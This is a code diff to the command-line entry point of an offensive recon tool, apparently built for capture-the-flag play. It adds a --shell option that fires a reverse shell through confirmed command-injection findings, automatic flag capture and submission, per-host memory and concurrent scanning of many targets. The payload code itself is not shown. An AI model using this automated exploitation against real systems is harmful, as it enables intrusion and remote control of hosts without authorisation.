@@ -2,10 +2,12 @@
 from __future__ import annotations
 
 import argparse
+import time
 from urllib.parse import urlparse
 
 from . import (config, scanner, web, loot as loot_mod, playbook, ai, farm_export,
-               advisor, ui, engine, repl, payloads, report as report_mod)
+               advisor, ui, engine, repl, payloads, report as report_mod,
+               memory_store, flags as flags_mod, exploit)
 
 
 def _host_only(target: str) -> str:
@@ -52,11 +54,35 @@ def build_parser():
                    metavar="DIR", help="export confirmed web vulns as AegisFarm exploits")
     p.add_argument("--report", metavar="FILE", default=None,
                    help="write a Markdown report of the run")
+    p.add_argument("--shell", metavar="LHOST:LPORT", default=None,
+                   help="on confirmed command-injection, fire a reverse shell to here")
+    p.add_argument("--submit", metavar="CMD", default=None,
+                   help="pipe captured flags to this command (farm submitter)")
+    p.add_argument("--no-memory", action="store_true",
+                   help="don't read/write per-host memory (~/.reconx)")
+    p.add_argument("--parallel", type=int, default=0, metavar="N",
+                   help="with many targets: scan N hosts at once (default: auto)")
+    p.add_argument("--quiet", action="store_true", help="skip the banner")
     return p
+
+
+BANNER = r"""
+  ___ ___  ___ ___  _ __ __  __
+ | '_/ -_)/ __/ _ \| '_ \\ \/ /   reconx-kit %s
+ |_| \___|\__/\___/|_| |_/>  <    recon -> triage -> loot -> farm
+                        /_/\_\\
+"""
 
 
 def run_one(host, args):
     ports = _parse_ports(args.ports)
+    t_start = time.time()
+
+    # 0) memory recall — have we seen this host before?
+    if not getattr(args, "no_memory", False):
+        prior = memory_store.load(host)
+        if prior:
+            print(ui.dim(memory_store.summary_line(prior)))
 
     # 1) scan
     mode = "fast" if getattr(args, "fast", False) else "normal"
@@ -105,6 +131,11 @@ def run_one(host, args):
         report.append(f"  CONFIRMED {h.cls} at {h.base}{h.path}?{h.param}=")
     rep["web"] = web_hits
 
+    # 3b) semi-auto exploitation: fire a reverse shell through confirmed cmd-injection
+    if getattr(args, "shell", None) and web_hits:
+        lhost, _, lport = args.shell.partition(":")
+        exploit.autoshell(web_hits, lhost, lport or "4444")
+
     # 4) loot
     if args.loot:
         print(ui.header("\n# Auto-loot (anonymous/null access + confirmed web vulns)"))
@@ -132,10 +163,25 @@ def run_one(host, args):
                              ("HTTP" if services[p].is_http else "")),
                          playbook.steps_for(services[p], host)) for p in sorted(services)]
 
+    # 7) collect + (optionally) submit any flags we captured
+    captured = flags_mod.report(host, rep, getattr(args, "submit", None))
+
     # report export
     if args.report:
         path = report_mod.write(rep, args.report)
         print(ui.green(f"\n# report written: {path}"))
+
+    # 8) persist per-host memory
+    if not getattr(args, "no_memory", False):
+        mp = memory_store.save(host, rep, captured)
+        if mp:
+            print(ui.dim(f"# memory updated: {mp}"))
+
+    # 9) TL;DR — the single best next move + how long it took
+    tip = engine.next_step(host, open_ports, web_hits, rep.get("findings", []))
+    print(ui.header("\n# ➤ NEXT  ") + ui.bold(tip))
+    print(ui.dim(f"  ({len(open_ports)} open ports, {len(web_hits)} web vuln(s), "
+                 f"{len(captured)} flag(s) · {time.time() - t_start:.1f}s)"))
 
     # 6) AI triage
     if args.ai:
@@ -170,19 +216,46 @@ def main(argv=None):
         return
 
     args = build_parser().parse_args(raw)
+    from . import __version__
+    if not getattr(args, "quiet", False):
+        print(ui.cyan(BANNER % __version__))
     hosts = _collect_targets(args)
     if not hosts:
-        print("no target. usage: run.py <ip> [--loot --steps --export DIR]  "
+        print("no target. usage: run.py <ip> [--auto --loot --steps]  "
               "| run.py --targets file.txt  | run.py advise <topic>")
         return
-    for i, host in enumerate(hosts):
-        if len(hosts) > 1:
-            print(ui.magenta(f"\n{'='*60}\n# TARGET {i+1}/{len(hosts)}: {host}\n{'='*60}"))
+
+    if len(hosts) == 1:
         try:
-            run_one(host, args)
+            run_one(hosts[0], args)
         except KeyboardInterrupt:
-            print("\n[interrupted — moving on]")
-            continue
+            print("\n[interrupted]")
+        return
+
+    # many targets: run them concurrently, buffer each host's output, print when done
+    conc = args.parallel if args.parallel > 0 else min(len(hosts), 5)
+    print(ui.magenta(f"# {len(hosts)} targets, {conc} at a time\n"))
+    _run_many(hosts, args, conc)
+
+
+def _run_many(hosts, args, conc):
+    import io
+    from concurrent.futures import ThreadPoolExecutor
+    from contextlib import redirect_stdout
+
+    def work(host):
+        buf = io.StringIO()
+        try:
+            with redirect_stdout(buf):
+                run_one(host, args)
+        except Exception as e:                    # noqa: BLE001
+            buf.write(f"[{host}] error: {e.__class__.__name__}\n")
+        return host, buf.getvalue()
+
+    with ThreadPoolExecutor(max_workers=conc) as ex:
+        for i, (host, out) in enumerate(ex.map(work, hosts), 1):
+            print(ui.magenta(f"\n{'='*60}\n# TARGET {i}/{len(hosts)}: {host}\n{'='*60}"))
+            print(out)
 
 
 if __name__ == "__main__":
